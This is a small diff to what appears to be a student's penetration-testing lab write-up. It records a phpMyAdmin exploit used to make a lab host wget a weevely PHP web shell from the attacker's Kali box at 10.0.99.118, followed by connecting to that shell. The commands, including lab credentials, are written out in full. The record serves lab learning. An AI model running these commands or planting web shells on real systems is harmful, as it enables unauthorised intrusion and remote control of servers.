@@ -42,7 +42,7 @@
 * Once that was created I tried switching users but was unsuccessful so I ended up generating a weevly script to pass to the web server so I could actually see errors and didn't have to type into the exploit everytime I wanted to run a command. To do so i ran the following
   * `weevely generate sec335 ring.php`
 * Then I started a web server on my kali box so I could wget the php file on the target
-  * webfsd -F -p 8080
+  * `webfsd -F -p 8080`
   * `python exploit.py 10.0.5.32 80 /phpmyadmin gandalf password "wget http://10.0.99.118:8080/ring.php"`
 * Now that the ring.php file was on the target I could get a shell into it with weevely
   * `weevely http://10.0.5.32/phpmyadmin/ring.php sec335`
